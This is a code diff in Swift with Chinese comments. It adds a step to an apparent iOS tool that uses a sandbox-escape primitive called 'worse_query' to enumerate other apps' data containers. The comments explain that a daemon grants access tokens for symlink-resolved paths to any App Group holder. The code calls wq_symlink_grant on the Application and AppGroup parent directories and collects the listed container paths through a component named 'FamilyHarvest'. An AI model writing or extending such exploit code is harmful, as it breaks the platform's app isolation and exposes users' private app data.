@@ -2120,6 +2120,33 @@ enum WQDirectContainerMap {
             }
             diagLine("diag: ls-containers added=" + String(lsAdded))
         }
+        // Step188：worse_query 原始原语 —— 把「容器父目录」用软链接法授权下来再列目录。
+        // 目录枚举（fsgetpath/FileManager）在 27.0.x 上看不到用户 App 容器，
+        // 但官方 PoC 证明：持有任意 App Group 时，daemon 会为软链接解析出的目标签发 token。
+        // 这里对 Data/Application 与 Shared/AppGroup 两个父目录各做一次，成功就能列全。
+        if api == .legacy {
+            let parents: [(String, String)] = [(appRoot, "Application"), (groupRoot, "AppGroup")]
+            for item in parents {
+                let rootPath = item.0
+                let name = item.1
+                let bare = rootPath.hasPrefix("/private/")
+                    ? String(rootPath.dropFirst("/private".count))
+                    : rootPath
+                let handle = wq_symlink_grant(bare)
+                var added = 0
+                if handle >= 0 {
+                    let listed = FamilyHarvest.posixList(rootPath)
+                    for entry in listed.names where !entry.isEmpty && entry != "." && entry != ".." {
+                        let full = rootPath + "/" + entry
+                        if seenPaths.insert(full).inserted {
+                            mergedPaths.append(full)
+                            added += 1
+                        }
+                    }
+                }
+                diagLine("diag: wq-symlink root=" + name + " ret=" + String(handle) + " listed=" + String(added))
+            }
+        }
         guard !mergedPaths.isEmpty else {
             log("grant-api=" + api.rawValue + " 容器枚举返回空（roots=\(scanRoots.count)）")
             return snap
